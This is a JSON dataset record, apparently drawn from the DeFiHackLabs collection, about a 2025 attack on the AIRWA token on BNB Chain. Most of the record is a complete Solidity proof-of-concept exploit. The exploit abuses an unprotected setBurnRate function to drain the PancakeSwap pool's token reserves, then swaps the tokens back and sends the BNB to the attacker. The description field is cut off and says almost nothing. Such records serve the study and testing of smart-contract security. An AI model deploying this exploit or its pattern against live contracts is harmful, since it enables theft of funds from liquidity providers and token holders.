@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250401_airwa",
+  "slug": "airwa_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "AIRWA",
+  "attack_date": "2025-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.0;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ 56.73 BNB\n// Attacker : https://bscscan.com/address/0x70f0406e0a50c53304194b2668ec853d664a3d9c\n// Attack Contract : https://bscscan.com/address/0x2a011580f1b1533006967bd6dc63af7ae5c82363\n// Vulnerable Contract : https://bscscan.com/address/0x3af7da38c9f68df9549ce1980eef4ac6b635223a\n// Attack Tx : https://bscscan.com/tx/0x5cf050cba486ec48100d5e5ad716380660e8c984d80f73ba888415bb540851a4\n\n// @Info\n// Vulnerable Contract Code :\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1908086092772900909\n// Hacking God : N/A\n\naddress constant AIRWA = 0x3Af7DA38C9F68dF9549Ce1980eEf4AC6B635223A;\naddress constant wBNB = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant BSC_USD = 0x55d398326f99059fF775485246999027B3197955;\naddress constant PANCAKE_ROUTER = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\naddress constant CAKE_LP = 0xc3551400c032cB0556dee1AD1dC78D1cbC64B7bb;\n\ncontract AIRWA_exp is BaseTestWithBalanceLog {\n    address attacker = makeAddr(\"attacker\");\n    uint256 blocknumToForkFrom = 48_050_724 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        // Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        // fundingToken = BSC_USD;\n\n        vm.label(attacker, \"Attacker\");\n        vm.label(AIRWA, \"AIRWA\");\n        vm.label(wBNB, \"WBNB\");\n        vm.label(BSC_USD, \"BSC-USD\");\n        vm.label(PANCAKE_ROUTER, \"PancakeSwap: Router v2\");\n        vm.label(CAKE_LP, \"0xc355_Cake-LP\");\n\n        vm.deal(attacker, 1 ether); // Give attacker some BNB\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"BNB balance before attack\", attacker.balance, 18);\n        vm.startPrank(attacker);\n        AttackContract attackContract = new AttackContract{value: 0.1 ether}();\n        attackContract.attack();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"BNB balance after attack\", attacker.balance, 18);\n    }\n\n    receive() external payable {}\n}\n\ncontract AttackContract {\n    address attacker;\n\n    constructor() payable {\n        attacker = msg.sender;\n    }\n\n    function attack() public {\n        address[] memory path = new address[](3);\n        path[0] = address(wBNB);\n        path[1] = address(BSC_USD);\n        path[2] = address(AIRWA);\n        IPancakeRouter(payable(PANCAKE_ROUTER)).swapExactETHForTokensSupportingFeeOnTransferTokens{value: 0.1 ether}(\n            0, path, address(this), block.timestamp + 10\n        );\n\n        uint256 balance = IAIRWA(AIRWA).balanceOf(address(this));\n        // console.log(\"Balance of AIRWA in attack contract:\", balance);\n        IAIRWA(AIRWA).setBurnRate(980);\n        IAIRWA(AIRWA).transfer(CAKE_LP, 0);\n        IAIRWA(AIRWA).setBurnRate(0);\n        IAIRWA(AIRWA).approve(PANCAKE_ROUTER, type(uint256).max);\n\n        path[0] = address(AIRWA);\n        path[1] = address(BSC_USD);\n        path[2] = address(wBNB);\n        IPancakeRouter(payable(PANCAKE_ROUTER)).swapExactTokensForETHSupportingFeeOnTransferTokens(\n            balance, 0, path, address(this), block.timestamp + 10\n        );\n    }\n\n    receive() external payable {\n        console.log(\"Received BNB:\", msg.value);\n        uint256 balance = address(this).balance;\n        // console.log(\"Current balance:\", balance);\n        if (balance > 0) {\n            payable(attacker).transfer(balance); // Send all BNB back to the attacker\n        }\n    }\n}\n\ninterface IAIRWA {\n    function setBurnRate(uint256 _burnRate) external;\n    function transfer(address recipient, uint256 amount) external returns (bool);\n    function balanceOf(address account) external view returns (uint256);\n    function approve(address spender, uint256 amount) external returns (bool);\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-04/AIRWA_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1908086092772900909"
+    ]
+  }
+}
